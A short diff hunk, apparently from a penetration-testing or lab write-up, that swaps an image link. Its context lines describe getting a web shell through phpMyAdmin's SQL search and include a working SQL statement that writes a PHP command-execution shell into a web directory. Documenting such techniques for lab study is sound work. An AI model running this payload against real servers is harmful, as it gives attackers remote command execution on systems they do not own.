@@ -513,7 +513,7 @@ Check if it this one: https://nvd.nist.gov/vuln/detail/CVE-2010-3056
 
 Via the SQL Search of the DB we can inject a script that upon calling will open a web shell, that we then can use for further exploits.[[yyy](https://www.securitynewspaper.com/2020/11/30/how-to-hack-mysql-databases-pentesting-phpmyadmin/)]
 
-![image](https://user-images.githubusercontent.com/64751701/210547452-a8070639-d91c-4615-ba26-faccffdbd078.png)
+![image](https://user-images.githubusercontent.com/70098821/213929284-320ea0e4-ff30-4e95-9339-67a9311aeb46.png)
 
 ```console
 SELECT "<pre><?php system($_GET[\'cmd\']) ?> <\pre>" INTO OUTFILE '/var/www/forum/templates_c/henneshell.php'
